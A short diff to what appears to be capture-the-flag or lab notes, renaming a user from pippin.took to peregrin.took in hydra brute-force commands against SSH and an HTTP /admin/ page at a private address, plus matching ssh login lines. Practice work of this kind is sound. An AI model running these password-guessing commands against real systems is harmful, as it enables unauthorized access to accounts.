@@ -105,14 +105,14 @@ hydra -l samwise -P samwise.mangled.txt -s 80 -f 10.0.5.21 http-get /admin/
 ```
 hydra -l bilbo.baggins -P bilbo.mangled.txt 10.0.5.21 -t 4 ssh
 hydra -l frodo.baggins -P frodo.mangled.txt 10.0.5.21 -t 4 ssh
-hydra -l pippin.took -P pippin.mangled.txt 10.0.5.21 -t 4 ssh
+hydra -l peregrin.took -P pippin.mangled.txt 10.0.5.21 -t 4 ssh
 hydra -l samwise.gamgee -P samwise.mangled.txt 10.0.5.21 -t 4 ssh
 
 
 
 ssh bilbo.baggins@10.0.5.21
 ssh frodo.baggins@10.0.5.21
-ssh pippin.took@10.0.5.21
+ssh peregrin.took@10.0.5.21
 ssh samwise.gamgee@10.0.5.21
 
 ```
